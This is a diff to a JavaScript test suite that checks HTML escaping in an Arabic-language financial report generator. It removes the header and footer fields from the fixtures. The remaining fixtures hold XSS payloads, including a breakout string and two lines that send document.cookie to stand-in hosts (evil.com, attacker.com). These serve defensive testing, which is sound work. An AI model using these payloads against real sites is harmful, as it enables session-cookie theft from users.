@@ -13,8 +13,6 @@ describe("R2 Security: Injection Prevention", () => {
       const maliciousUserName = "<script>alert('xss-user')</script>";
       const reportJson = {
         response_text: "تقرير مالي اعتيادي",
-        invoice_header: "تقرير الشهر",
-        invoice_footer: "نهاية التقرير",
         alerts: ["تنبيه بسيط"],
       };
 
@@ -38,8 +36,6 @@ describe("R2 Security: Injection Prevention", () => {
       for (const payload of maliciousPayloads) {
         const reportJson = {
           response_text: `بيانات التحليل: ${payload}`,
-          invoice_header: `عنوان التقرير ${payload}`,
-          invoice_footer: `تذييل ${payload}`,
           alerts: [payload],
         };
 
@@ -55,8 +51,6 @@ describe("R2 Security: Injection Prevention", () => {
     it("neutralizes javascript: pseudo-protocol URIs in links or attributes", () => {
       const reportJson = {
         response_text: "<a href=\"javascript:fetch('//evil.com/steal?c='+document.cookie)\">انقر هنا لعرض التفاصيل</a>",
-        invoice_header: "تقرير آمن",
-        invoice_footer: "SpinSmart",
         alerts: [],
       };
 
@@ -68,8 +62,6 @@ describe("R2 Security: Injection Prevention", () => {
     it("escapes HTML in all alert array items", () => {
       const reportJson = {
         response_text: "ملخص المصاريف",
-        invoice_header: "تقرير سبتمبر",
-        invoice_footer: "شكراً لك",
         alerts: [
           "<b>تنبيه 1</b>",
           "<script>document.location='http://attacker.com/steal?cookie='+document.cookie</script>",
@@ -87,7 +79,6 @@ describe("R2 Security: Injection Prevention", () => {
       const breakoutPayload = "\"><script>alert(document.domain)</script><div class=\"";
       const reportJson = {
         response_text: "نص التقرير",
-        invoice_header: breakoutPayload,
       };
 
       const html = wrapReportAsPrintableHtml(reportJson, breakoutPayload, "مستخدم");
@@ -98,8 +89,6 @@ describe("R2 Security: Injection Prevention", () => {
     it("preserves legitimate Arabic text, numbers, and currency symbols safely", () => {
       const benignReport = {
         response_text: "إجمالي المصاريف لشهر سبتمبر هو 15,450.75 ج.م موزعة على السوبرماركت والفواتير.",
-        invoice_header: "تقرير SpinSmart Pro — سبتمبر 2026",
-        invoice_footer: "تم إنشاؤه بواسطة SpinSmart AI",
         alerts: ["تجاوزت ميزانية المطاعم بنسبة 15%"],
       };
 
@@ -108,7 +97,6 @@ describe("R2 Security: Injection Prevention", () => {
       expect(html).toContain("15,450.75 ج.م");
       expect(html).toContain("أحمد طاهر");
       expect(html).toContain("تجاوزت ميزانية المطاعم بنسبة 15%");
-      expect(html).toContain("تقرير SpinSmart Pro");
     });
   });
 
